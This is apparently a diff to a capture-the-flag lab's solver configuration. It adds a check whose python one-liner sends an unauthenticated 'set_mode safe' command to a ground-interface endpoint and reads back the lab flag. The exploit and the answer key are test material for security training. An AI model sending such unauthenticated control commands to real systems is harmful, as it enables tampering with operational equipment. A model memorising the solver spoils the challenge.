@@ -23,6 +23,9 @@ solver:
   - name: The ground interface accepts an unauthenticated mode change
     command: python3 -c "import json,urllib.request;req=urllib.request.Request('http://{target.bus}:8080/command',data=json.dumps({'command':'set_mode','mode':'safe'}).encode(),headers={'Content-Type':'application/json'});r=json.load(urllib.request.urlopen(req,timeout=10));print('ok' if r.get('accepted') else 'rejected')"
     expect: ok
+  - name: The unauthenticated command response returns the lab flag
+    command: python3 -c "import json,urllib.request;req=urllib.request.Request('http://{target.bus}:8080/command',data=json.dumps({'command':'set_mode','mode':'safe'}).encode(),headers={'Content-Type':'application/json'});r=json.load(urllib.request.urlopen(req,timeout=10));print(r.get('flag',''))"
+    expect: OCR{
 expected_flag_count: 1
 expected_flag: '{flag}'
 forbidden_networks:
